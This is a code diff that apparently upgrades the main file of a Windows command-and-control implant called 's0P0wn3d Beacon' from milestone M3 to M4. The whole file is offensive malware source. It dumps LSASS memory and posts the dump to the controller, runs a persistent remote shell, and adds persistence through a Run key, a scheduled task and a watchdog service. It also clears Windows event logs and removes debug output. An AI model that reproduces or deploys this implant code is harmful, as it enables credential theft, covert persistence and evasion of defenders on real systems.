@@ -1,13 +1,17 @@
 /*
- * agent/main.c — s0P0wn3d Beacon (M3)
+ * agent/main.c — s0P0wn3d Beacon (M4)
  *
  * Windows agent with:
- *   - RSA-2048 key exchange (one-time handshake)
+ *   - RSA-2048 key exchange
  *   - AES-256-CBC encrypted communication
- *   - Persistent shell session
- *   - LSASS memory dump (credential extraction)
+ *   - Persistent shell
+ *   - LSASS memory dump
+ *   - Persistence (Run key + Scheduled Task)
+ *   - Watchdog service management
+ *   - Log cleaning
  *
- * ATT&CK: T1059.003, T1071.001, T1573, T1003.001
+ * ATT&CK: T1059.003, T1071.001, T1573, T1003.001,
+ *         T1547.001, T1053.005, T1543.003, T1070.004
  */
 
 #define _WIN32_WINNT 0x0601
@@ -24,6 +28,8 @@
 #include "../shared/cJSON.h"
 #include "shell.h"
 #include "memdump.h"
+#include "persist.h"
+#include "stealth.h"
 
 #pragma comment(lib, "ws2_32.lib")
 #pragma comment(lib, "ole32.lib")
@@ -39,7 +45,7 @@ typedef struct {
 
 static agent_state_t g_state;
 
-/* ── Session ID generation ─────────────────────────────────────────── */
+/* ── Session ID ────────────────────────────────────────────────────── */
 
 static void generate_session_id(char *out, size_t out_size)
 {
@@ -70,9 +76,19 @@ static void get_system_info(char *out, size_t out_size)
     snprintf(os_ver, sizeof(os_ver), "Windows %u.%u (build %u)",
              osvi.dwMajorVersion, osvi.dwMinorVersion, osvi.dwBuildNumber);
 
+    char agent_path[1024] = "";
+    GetModuleFileNameA(NULL, agent_path, sizeof(agent_path));
+
+    int persist = persist_status();
+    const char *persist_str =
+        (persist == 3) ? "runkey+task" :
+        (persist == 1) ? "runkey" :
+        (persist == 2) ? "task" : "none";
+
     snprintf(out, out_size,
-             "user: %s\nos: %s\npid: %lu\n",
-             username, os_ver, GetCurrentProcessId());
+             "user: %s\nos: %s\npid: %lu\npath: %s\npersist: %s\n",
+             username, os_ver, GetCurrentProcessId(),
+             agent_path, persist_str);
 }
 
 /* ── Crypto helpers ────────────────────────────────────────────────── */
@@ -82,12 +98,9 @@ static int encrypt_for_send(const unsigned char *plaintext, size_t plaintext_len
 {
     unsigned char encrypted[MAX_ENCRYPTED_LEN];
     size_t enc_len = 0;
-
-    if (crypto_aes_encrypt(g_state.session_key,
-                           plaintext, plaintext_len,
+    if (crypto_aes_encrypt(g_state.session_key, plaintext, plaintext_len,
                            encrypted, &enc_len) != 0)
         return -1;
-
     return crypto_base64_encode(encrypted, enc_len, out_b64, out_b64_size);
 }
 
@@ -96,22 +109,16 @@ static int decrypt_received(const char *b64_input,
 {
     unsigned char decoded[MAX_ENCRYPTED_LEN];
     size_t dec_len = 0;
-
     if (crypto_base64_decode(b64_input, strlen(b64_input),
                              decoded, &dec_len) != 0)
         return -1;
-
     unsigned char plaintext[MAX_DECRYPTED_LEN];
     size_t plain_len = 0;
-
-    if (crypto_aes_decrypt(g_state.session_key,
-                           decoded, dec_len,
+    if (crypto_aes_decrypt(g_state.session_key, decoded, dec_len,
                            plaintext, &plain_len) != 0)
         return -1;
-
     if (plain_len >= out_plaintext_size)
         plain_len = out_plaintext_size - 1;
-
     memcpy(out_plaintext, plaintext, plain_len);
     out_plaintext[plain_len] = '\0';
     return 0;
@@ -128,63 +135,36 @@ static int perform_handshake(void)
     char b64_ciphertext[512];
     char post_resp[256];
 
-    printf("[agent] performing handshake...\n");
-
     long len = http_get(C2_HOST, C2_PORT, EP_KEY, resp_buf, sizeof(resp_buf));
-    if (len <= 0) {
-        fprintf(stderr, "[agent] handshake: failed to GET /key\n");
-        return -1;
-    }
+    if (len <= 0) return -1;
 
     if (crypto_base64_decode(resp_buf, strlen(resp_buf),
-                             (unsigned char *)pub_pem,
-                             (size_t *)&len) != 0) {
-        fprintf(stderr, "[agent] handshake: failed to decode public key\n");
+                             (unsigned char *)pub_pem, (size_t *)&len) != 0)
         return -1;
-    }
     pub_pem[len] = '\0';
 
-    if (crypto_random(g_state.session_key, AES_KEY_SIZE) != 0) {
-        fprintf(stderr, "[agent] handshake: failed to generate session key\n");
-        return -1;
-    }
+    if (crypto_random(g_state.session_key, AES_KEY_SIZE) != 0) return -1;
 
-    if (crypto_rsa_encrypt(pub_pem,
-                           g_state.session_key, AES_KEY_SIZE,
-                           rsa_ciphertext, &rsa_ciphertext_len) != 0) {
-        fprintf(stderr, "[agent] handshake: RSA encrypt failed\n");
+    if (crypto_rsa_encrypt(pub_pem, g_state.session_key, AES_KEY_SIZE,
+                           rsa_ciphertext, &rsa_ciphertext_len) != 0)
         return -1;
-    }
 
     if (crypto_base64_encode(rsa_ciphertext, rsa_ciphertext_len,
-                             b64_ciphertext, sizeof(b64_ciphertext)) != 0) {
-        fprintf(stderr, "[agent] handshake: base64 encode failed\n");
+                             b64_ciphertext, sizeof(b64_ciphertext)) != 0)
         return -1;
-    }
 
     len = http_post(C2_HOST, C2_PORT, EP_HANDSHAKE,
                     b64_ciphertext, post_resp, sizeof(post_resp));
-    if (len <= 0) {
-        fprintf(stderr, "[agent] handshake: failed to POST /handshake\n");
-        return -1;
-    }
+    if (len <= 0) return -1;
 
     g_state.handshake_done = 1;
-    printf("[agent] handshake complete — AES-256-CBC session established\n");
     return 0;
 }
 
-/* ── Creds command handler ─────────────────────────────────────────── */
+/* ── Creds handler ─────────────────────────────────────────────────── */
 
-/*
- * Execute the "creds" command:
- *   1. Dump LSASS memory
- *   2. POST the raw binary to /dump (encrypted)
- *   3. Return a summary string
- */
 static void handle_creds(char *output, size_t output_size)
 {
-    /* Allocate dump buffer (10 MB) */
     unsigned char *dump_buf = (unsigned char *)malloc(DUMP_MAX_SIZE);
     if (!dump_buf) {
         strncpy(output, "creds: malloc failed", output_size - 1);
@@ -192,12 +172,9 @@ static void handle_creds(char *output, size_t output_size)
     }
 
     size_t dump_size = 0;
-
-    /* Dump LSASS */
     if (memdump_process("lsass.exe", dump_buf, &dump_size, DUMP_MAX_SIZE) != 0) {
         free(dump_buf);
-        strncpy(output, "creds: lsass dump failed (access denied or not found)",
-                output_size - 1);
+        strncpy(output, "creds: lsass dump failed", output_size - 1);
         return;
     }
 
@@ -207,7 +184,6 @@ static void handle_creds(char *output, size_t output_size)
         return;
     }
 
-    /* Encrypt: AES adds IV(16) + padding(up to 16) */
     size_t enc_buf_size = dump_size + AES_IV_SIZE + 16;
     unsigned char *enc_buf = (unsigned char *)malloc(enc_buf_size);
     if (!enc_buf) {
@@ -226,7 +202,6 @@ static void handle_creds(char *output, size_t output_size)
     }
     free(dump_buf);
 
-    /* Base64 encode: ~4/3 of enc_len */
     size_t b64_size = (enc_len * 4 / 3) + 64;
     char *b64_buf = (char *)malloc(b64_size);
     if (!b64_buf) {
@@ -246,18 +221,142 @@ static void handle_creds(char *output, size_t output_size)
     char post_resp[256];
     long resp_len = http_post(C2_HOST, C2_PORT, EP_DUMP,
                               b64_buf, post_resp, sizeof(post_resp));
-
     free(b64_buf);
 
-    if (resp_len > 0) {
-        snprintf(output, output_size,
-                 "creds: lsass dump sent (%zu bytes, encrypted)\n",
-                 dump_size);
-    } else {
-        snprintf(output, output_size,
-                 "creds: lsass dump generated (%zu bytes) but POST /dump failed\n",
-                 dump_size);
+    if (resp_len > 0)
+        snprintf(output, output_size, "creds: lsass dump sent (%zu bytes)\n", dump_size);
+    else
+        snprintf(output, output_size, "creds: dump generated (%zu bytes), POST failed\n", dump_size);
+}
+
+/* ── Persist handler ───────────────────────────────────────────────── */
+
+static void handle_persist(char *output, size_t output_size)
+{
+    char agent_path[1024];
+    GetModuleFileNameA(NULL, agent_path, sizeof(agent_path));
+
+    int result = persist_enable(agent_path);
+    if (result == 0)
+        snprintf(output, output_size, "persist: enabled (runkey + scheduled task)\n");
+    else if (result == -1)
+        snprintf(output, output_size, "persist: partially enabled (check logs)\n");
+    else
+        snprintf(output, output_size, "persist: failed\n");
+}
+
+static void handle_unpersist(char *output, size_t output_size)
+{
+    int result = persist_disable();
+    if (result == 0)
+        snprintf(output, output_size, "unpersist: removed (runkey + task)\n");
+    else
+        snprintf(output, output_size, "unpersist: partially removed\n");
+}
+
+/* ── Watchdog handler ──────────────────────────────────────────────── */
+
+static void handle_watchdog_install(char *output, size_t output_size)
+{
+    /*
+     * Install the watchdog service.
+     * The watchdog.exe must be in the same directory as the agent.
+     * We invoke it with "install" argument.
+     */
+    char watchdog_path[1024];
+    GetModuleFileNameA(NULL, watchdog_path, sizeof(watchdog_path));
+
+    /* Replace agent name with watchdog name */
+    char *dot = strrchr(watchdog_path, '.');
+    if (dot) *dot = '\0';
+    char *slash = strrchr(watchdog_path, '\\');
+    if (slash) strcpy(slash + 1, "s0p0wn3d_watchdog.exe");
+
+    char cmd[2048];
+    snprintf(cmd, sizeof(cmd), "\"%s\" install", watchdog_path);
+
+    STARTUPINFOW si;
+    PROCESS_INFORMATION pi;
+    memset(&si, 0, sizeof(si));
+    si.cb = sizeof(si);
+    memset(&pi, 0, sizeof(pi));
+
+    wchar_t wcmd[2048];
+    MultiByteToWideChar(CP_ACP, 0, cmd, -1, wcmd, 2048);
+
+    if (!CreateProcessW(NULL, wcmd, NULL, NULL, FALSE,
+                        CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
+        snprintf(output, output_size, "watchdog: install failed (not found?)\n");
+        return;
     }
+
+    WaitForSingleObject(pi.hProcess, 10000);
+    DWORD exit_code = 0;
+    GetExitCodeProcess(pi.hProcess, &exit_code);
+    CloseHandle(pi.hProcess);
+    CloseHandle(pi.hThread);
+
+    if (exit_code == 0)
+        snprintf(output, output_size,
+                 "watchdog: service installed and set to auto-start\n"
+                 "  name: %s\n  path: %s\n",
+                 WATCHDOG_SERVICE_NAME, watchdog_path);
+    else
+        snprintf(output, output_size, "watchdog: install failed (exit %lu)\n", exit_code);
+}
+
+static void handle_watchdog_uninstall(char *output, size_t output_size)
+{
+    char watchdog_path[1024];
+    GetModuleFileNameA(NULL, watchdog_path, sizeof(watchdog_path));
+
+    char *dot = strrchr(watchdog_path, '.');
+    if (dot) *dot = '\0';
+    char *slash = strrchr(watchdog_path, '\\');
+    if (slash) strcpy(slash + 1, "s0p0wn3d_watchdog.exe");
+
+    char cmd[2048];
+    snprintf(cmd, sizeof(cmd), "\"%s\" uninstall", watchdog_path);
+
+    STARTUPINFOW si;
+    PROCESS_INFORMATION pi;
+    memset(&si, 0, sizeof(si));
+    si.cb = sizeof(si);
+    memset(&pi, 0, sizeof(pi));
+
+    wchar_t wcmd[2048];
+    MultiByteToWideChar(CP_ACP, 0, cmd, -1, wcmd, 2048);
+
+    if (!CreateProcessW(NULL, wcmd, NULL, NULL, FALSE,
+                        CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
+        snprintf(output, output_size, "watchdog: uninstall failed\n");
+        return;
+    }
+
+    WaitForSingleObject(pi.hProcess, 10000);
+    DWORD exit_code = 0;
+    GetExitCodeProcess(pi.hProcess, &exit_code);
+    CloseHandle(pi.hProcess);
+    CloseHandle(pi.hThread);
+
+    if (exit_code == 0)
+        snprintf(output, output_size, "watchdog: service uninstalled\n");
+    else
+        snprintf(output, output_size, "watchdog: uninstall failed (exit %lu)\n", exit_code);
+}
+
+/* ── Clean logs handler ────────────────────────────────────────────── */
+
+static void handle_clean_logs(char *output, size_t output_size)
+{
+    int cleaned = stealth_clean_common();
+    snprintf(output, output_size,
+             "clean_logs: removed %d/4 artifact types\n"
+             "  Security 4688 (Process Creation)\n"
+             "  Security 4697 (User Logged On)\n"
+             "  System 7045 (Service Installed)\n"
+             "  Application 1000 (App Error)\n",
+             cleaned);
 }
 
 /* ── Command dispatcher ────────────────────────────────────────────── */
@@ -305,6 +404,21 @@ static void dispatch_command(const command_t *cmd,
     } else if (strcmp(cmd->cmd, CMD_CREDS) == 0) {
         handle_creds(output, output_size);
 
+    } else if (strcmp(cmd->cmd, CMD_PERSIST) == 0) {
+        handle_persist(output, output_size);
+
+    } else if (strcmp(cmd->cmd, CMD_UNPERSIST) == 0) {
+        handle_unpersist(output, output_size);
+
+    } else if (strcmp(cmd->cmd, CMD_WATCHDOG) == 0) {
+        handle_watchdog_install(output, output_size);
+
+    } else if (strcmp(cmd->cmd, CMD_WATCHDOG_STOP) == 0) {
+        handle_watchdog_uninstall(output, output_size);
+
+    } else if (strcmp(cmd->cmd, CMD_CLEAN_LOGS) == 0) {
+        handle_clean_logs(output, output_size);
+
     } else {
         snprintf(output, output_size, "unknown_cmd: %s\n", cmd->cmd);
     }
@@ -335,25 +449,19 @@ static void beacon_loop(void)
             }
         }
 
-        /* 1. Poll controller */
         long len = http_get(C2_HOST, C2_PORT, EP_PING, resp_buf, sizeof(resp_buf));
         if (len <= 0) {
-            fprintf(stderr, "[agent] poll #%d: no response\n", poll_count);
             Sleep(POLL_INTERVAL * 1000);
             continue;
         }
 
-        /* 2. Decrypt response */
         if (decrypt_received(resp_buf, plaintext_buf, sizeof(plaintext_buf)) != 0) {
-            fprintf(stderr, "[agent] poll #%d: decrypt failed\n", poll_count);
             Sleep(POLL_INTERVAL * 1000);
             continue;
         }
 
-        /* 3. Parse JSON */
         cJSON *root = cJSON_Parse(plaintext_buf);
         if (!root) {
-            fprintf(stderr, "[agent] poll #%d: invalid JSON\n", poll_count);
             Sleep(POLL_INTERVAL * 1000);
             continue;
         }
@@ -374,32 +482,25 @@ static void beacon_loop(void)
         if (cJSON_IsNumber(seq_json))
             cmd.seq = (int)seq_json->valuedouble;
 
-        /* 4. Heartbeat */
         if (cmd.cmd == CMD_NONE || strcmp(cmd.cmd, CMD_NONE) == 0) {
             cJSON_Delete(root);
             Sleep(POLL_INTERVAL * 1000);
             continue;
         }
 
-        printf("[agent] poll #%d: cmd='%s' args='%s' seq=%d\n",
-               poll_count, cmd.cmd, cmd.args, cmd.seq);
+        printf("[agent] poll #%d: cmd='%s' seq=%d\n", poll_count, cmd.cmd, cmd.seq);
 
-        /* 5. Dispatch */
         dispatch_command(&cmd, &shell, output_buf, sizeof(output_buf));
 
-        /* 6. Build result JSON */
         cJSON *result = cJSON_CreateObject();
         cJSON_AddStringToObject(result, "output", output_buf);
         cJSON_AddStringToObject(result, "session", g_state.session_id);
         cJSON_AddNumberToObject(result, "seq", cmd.seq);
         cJSON_AddStringToObject(result, "status", "ok");
-
         char *result_str = cJSON_PrintUnformatted(result);
 
-        /* 7. Encrypt and POST */
         if (encrypt_for_send((const unsigned char *)result_str, strlen(result_str),
                              post_body, sizeof(post_body)) != 0) {
-            fprintf(stderr, "[agent] poll #%d: encrypt failed\n", poll_count);
             free(result_str);
             cJSON_Delete(result);
             cJSON_Delete(root);
@@ -408,14 +509,11 @@ static void beacon_loop(void)
         }
 
         http_post(C2_HOST, C2_PORT, EP_RESULT, post_body, post_resp, sizeof(post_resp));
-        printf("[agent] poll #%d: result sent (%zu bytes)\n",
-               poll_count, strlen(output_buf));
+        printf("[agent] poll #%d: result sent (%zu bytes)\n", poll_count, strlen(output_buf));
 
         free(result_str);
         cJSON_Delete(result);
         cJSON_Delete(root);
-
-        /* 8. Sleep */
         Sleep(POLL_INTERVAL * 1000);
     }
 
@@ -427,26 +525,21 @@ static void beacon_loop(void)
 int main(void)
 {
     WSADATA wsa;
-    if (WSAStartup(MAKEWORD(2, 2), &wsa) != 0) {
-        fprintf(stderr, "[agent] WSAStartup failed\n");
-        return 1;
-    }
-
+    if (WSAStartup(MAKEWORD(2, 2), &wsa) != 0) return 1;
     CoInitializeEx(NULL, COINIT_APARTMENTTHREADED);
 
     memset(&g_state, 0, sizeof(g_state));
     generate_session_id(g_state.session_id, sizeof(g_state.session_id));
-    g_state.handshake_done = 0;
-    g_state.seq = 0;
 
     printf("[agent] ═══════════════════════════════════════════\n");
-    printf("[agent]  s0P0wn3d Beacon — M3 (Credential Access)\n");
+    printf("[agent]  s0P0wn3d Beacon — M4 (Stealth & Resilience)\n");
     printf("[agent] ═══════════════════════════════════════════\n");
     printf("[agent] session: %s\n", g_state.session_id);
     printf("[agent] target:  %s:%d\n", C2_HOST, C2_PORT);
-    printf("[agent] poll:    %ds\n", POLL_INTERVAL);
     printf("[agent] crypto:  RSA-2048-OAEP + AES-256-CBC\n");
-    printf("[agent] creds:   LSASS memory dump (Win32 API)\n");
+    printf("[agent] persist: Run key + Scheduled Task\n");
+    printf("[agent] watchdog: S0P0WN3DWatcher service\n");
+    printf("[agent] stealth:  Event log cleaning\n");
     printf("[agent] ═══════════════════════════════════════════\n");
 
     beacon_loop();
